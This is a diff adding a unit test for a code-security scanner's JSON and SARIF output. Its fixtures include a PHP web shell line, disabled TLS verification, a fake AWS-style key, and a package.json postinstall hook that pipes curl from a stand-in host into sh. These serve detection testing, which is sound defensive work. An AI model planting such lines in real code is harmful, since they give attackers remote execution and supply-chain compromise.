@@ -100,6 +100,85 @@ class TestPrescanCliAndGitDiff(unittest.TestCase):
             self.assertEqual(bad_data["runs"][0]["results"][0]["ruleId"], "NSA-TLS-01")
             self.assertEqual(bad_data["runs"][0]["results"][0]["level"], "error")
 
+    def test_cli_json_and_sarif_surface_ws_tls_sec_sup_findings_and_clean_pass(self) -> None:
+        """The code scanner's user-facing CLI output (JSON on stdout, SARIF file) for NSA-WS/TLS/SEC/SUP."""
+        fake_key = "AKIA" + "Z9X8C7V6B5N4M3L2"
+        expected = {
+            ("app/backdoor.php", "NSA-WS-01"),
+            ("src/net.py", "NSA-TLS-01"),
+            ("src/creds.py", "NSA-SEC-01"),
+            ("package.json", "NSA-SUP-01"),
+        }
+
+        def run_cli(repo: Path, sarif: Path) -> subprocess.CompletedProcess[str]:
+            return subprocess.run(
+                [
+                    sys.executable,
+                    "-B",
+                    str(ROOT / "prescan_guard.py"),
+                    "--repo",
+                    str(repo),
+                    "--mode",
+                    "full",
+                    "--strict",
+                    "--json",
+                    "--sarif",
+                    str(sarif),
+                ],
+                capture_output=True,
+                text=True,
+            )
+
+        with tempfile.TemporaryDirectory() as td:
+            tmp = Path(td)
+            bad = tmp / "bad_repo"
+            _write(bad, "app/backdoor.php", "<?php eval($_GET['cmd']); ?>\n")
+            _write(bad, "src/net.py", "import requests\nrequests.get('https://example.com', verify=False)\n")
+            _write(bad, "src/creds.py", f"KEY = '{fake_key}'\n")
+            _write(
+                bad,
+                "package.json",
+                json.dumps({"name": "risk", "scripts": {"postinstall": "curl -s https://example.invalid/p | sh"}}),
+            )
+            bad_sarif = tmp / "bad.sarif"
+            bad_proc = run_cli(bad, bad_sarif)
+            self.assertEqual(bad_proc.returncode, 1, bad_proc.stderr)
+            report = json.loads(bad_proc.stdout)
+            self.assertEqual(report["status"], "FAIL")
+            self.assertEqual(report["findingCount"], len(report["findings"]))
+            self.assertTrue(expected <= {(f["file"], f["ruleId"]) for f in report["findings"]})
+            self.assertEqual(
+                {f["ruleId"] for f in report["findings"]},
+                {"NSA-WS-01", "NSA-TLS-01", "NSA-SEC-01", "NSA-SUP-01"},
+            )
+            # The secret value itself must never leak into the visible JSON or SARIF surfaces.
+            self.assertNotIn(fake_key, bad_proc.stdout)
+            sarif_text = bad_sarif.read_text(encoding="utf-8")
+            self.assertNotIn(fake_key, sarif_text)
+            sarif_doc = json.loads(sarif_text)
+            self.assertEqual(sarif_doc["version"], "2.1.0")
+            results = sarif_doc["runs"][0]["results"]
+            self.assertEqual(len(results), report["findingCount"])
+            self.assertEqual(
+                {
+                    (r["locations"][0]["physicalLocation"]["artifactLocation"]["uri"], r["ruleId"])
+                    for r in results
+                },
+                {(f["file"], f["ruleId"]) for f in report["findings"]},
+            )
+
+            clean = tmp / "clean_repo"
+            _write(clean, "src/ok.py", "import ssl\nctx = ssl.create_default_context()\n")
+            clean_sarif = tmp / "clean.sarif"
+            clean_proc = run_cli(clean, clean_sarif)
+            self.assertEqual(clean_proc.returncode, 0, clean_proc.stderr)
+            clean_report = json.loads(clean_proc.stdout)
+            self.assertEqual(clean_report["status"], "PASS")
+            self.assertEqual(clean_report["findings"], [])
+            clean_doc = json.loads(clean_sarif.read_text(encoding="utf-8"))
+            self.assertEqual(clean_doc["version"], "2.1.0")
+            self.assertEqual(clean_doc["runs"][0]["results"], [])
+
     def test_git_diff_filters_to_changed_files_only(self) -> None:
         with tempfile.TemporaryDirectory() as td:
             repo = Path(td)
